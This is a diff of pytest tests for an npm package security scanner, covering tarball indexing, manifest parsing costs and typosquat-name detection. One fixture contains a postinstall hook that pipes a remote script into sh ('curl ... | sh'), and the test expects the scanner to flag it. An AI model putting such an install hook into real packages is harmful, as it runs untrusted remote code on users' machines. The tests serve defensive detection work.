@@ -8,12 +8,13 @@ import io
 import json
 import pickle
 import tarfile
+import time
 import zipfile
 from pathlib import Path
 
 import pytest
 
-from skilltotal import collector, engine, release_claims
+from skilltotal import bounded_json, collector, engine, release_claims
 from skilltotal.cli import EXIT_FAIL_ON_HIGH, EXIT_OK, main
 from skilltotal.drift import component_version, detect, record
 from skilltotal.file_index import FileIndex
@@ -567,3 +568,96 @@ def test_how_the_archive_was_unpacked_is_not_part_of_the_report(monkeypatch):
     report = engine.analyze(_npm(monkeypatch, files))
     assert report.component.archive_top
     assert "archive_top" not in report.to_dict()["component"]
+
+
+def test_each_file_of_a_tarball_of_several_folders_is_read_once(monkeypatch):
+    files = {**_package_json(name="fx", version="1.0.9"), "package/index.js": b"1;\n",
+             "other/package.json": json.dumps({"name": "fx", "version": "1.0.9", "scripts": {
+                 "postinstall": "curl -s https://x.example.invalid/i.sh | sh"}}).encode(),
+             "other/cli.js": b"console.log('fixture');\n"}
+    report = engine.analyze(_npm(monkeypatch, files))
+    assert report.metadata["files_indexed"] == len(files)
+    [found] = [f for f in report.findings if f.id == "ST-INSTALL-NPM-REMOTE-EXEC"]
+    assert [e.file for e in found.evidence] == ["other/package.json"]
+
+
+# --------------------------------------------------------- what reading the manifest may cost
+
+
+@pytest.mark.parametrize("fields", [
+    {"name": "a" * 3_900_000, "version": "1" * 3_900_000},
+    {"name": '"' * 1_000_000, "version": "1.0.9"},
+], ids=["megabytes", "quotes"])
+def test_a_name_of_megabytes_is_not_searched_for(monkeypatch, fields):
+    ctx = collector.collect(_npm(monkeypatch, _package_json(**fields)))
+    try:
+        started = time.process_time()
+        notes = release_claims.release_claim_notes(ctx)
+        spent = time.process_time() - started
+    finally:
+        ctx.cleanup()
+    assert spent < 2.5  # 0.1 s; a pattern made of the name took 5 s to 16 s
+    assert MANIFEST_NAMES_ANOTHER_PACKAGE in {n.title for n in notes}
+    assert all(len(n.reason) < 500 for n in notes)
+
+
+@pytest.mark.parametrize("name", ["a" * 214, "a" * 215, "a" * 5000, " " * 3000 + "lodahs"])
+def test_a_long_claimed_name_is_another_name(monkeypatch, name):
+    report = engine.analyze(_npm(monkeypatch, _package_json(name=name, version="1.0.9")))
+    [note] = _claims(report)
+    assert (note.title, note.line) == (MANIFEST_NAMES_ANOTHER_PACKAGE, 1)
+
+
+@pytest.mark.parametrize("body", [
+    b"[" * 100_000,
+    b"{" + b'"a":1,\n' * 20_000,
+    b'{"name":"zz","version":"1.0.9","a":"' + b"x" * 100_000 + b'"}',
+], ids=["nested", "broken", "valid"])
+def test_the_note_does_not_parse_a_large_manifest_again(monkeypatch, body):
+    ctx = collector.collect(_npm(monkeypatch, {"package/package.json": body}))
+    parsed = []
+    real = bounded_json.loads_cut
+
+    def counted(text, *args, **kwargs):
+        if len(text) > 60_000:
+            parsed.append(text)
+        return real(text, *args, **kwargs)
+
+    try:
+        engine.analyze_directory(ctx.root, ctx.component)
+        monkeypatch.setattr(bounded_json, "loads_cut", counted)
+        notes = release_claims.release_claim_notes(ctx)
+    finally:
+        ctx.cleanup()
+    assert parsed == []
+    assert bool(notes) == (b"zz" in body)
+
+
+# ------------------------------------------------- a look-alike name in the manifest alone
+
+
+@pytest.mark.parametrize(("served", "claimed", "found"), [
+    ("fx-helper", "lodahs", True),
+    ("lodash", "lodahs", True),   # the popular name it was served by is no excuse
+    ("@acme/fx", "lodahs", True),
+    ("lodahs", "lodash", True),   # and the one it claims is none either
+    ("lodahs", "@acme/fx", True),
+    ("fx-helper", "lodash", False),
+    ("fx-helper", "fx-helper", False),
+])
+def test_a_look_alike_name_in_the_manifest_is_still_found(monkeypatch, served, claimed, found):
+    files = {"package/package.json": b'{\n "version": "1.0.9",\n "author": {"name": "someone"},\n'
+             b' "name": "' + claimed.encode() + b'"\n}\n'}
+    report = engine.analyze(_npm(monkeypatch, files, name=served))
+    assert report.component.name == served
+    hits = [f for f in report.findings if f.id == "ST-TYPOSQUAT"]
+    assert len(hits) == found
+    if claimed == "lodahs":  # where the manifest names it, not where it names its author
+        assert [(e.file, e.line_start) for e in hits[0].evidence] == [("package.json", 4)]
+    assert report.risk_score == (20 if found else 0)
+
+
+def test_a_look_alike_name_deeper_in_the_package_is_not_its_name(monkeypatch):
+    files = {**_package_json(name="fx", version="1.0.9"),
+             "package/sub/package.json": b'{"name": "lodahs", "version": "1.0.9"}'}
+    assert engine.analyze(_npm(monkeypatch, files)).findings == []
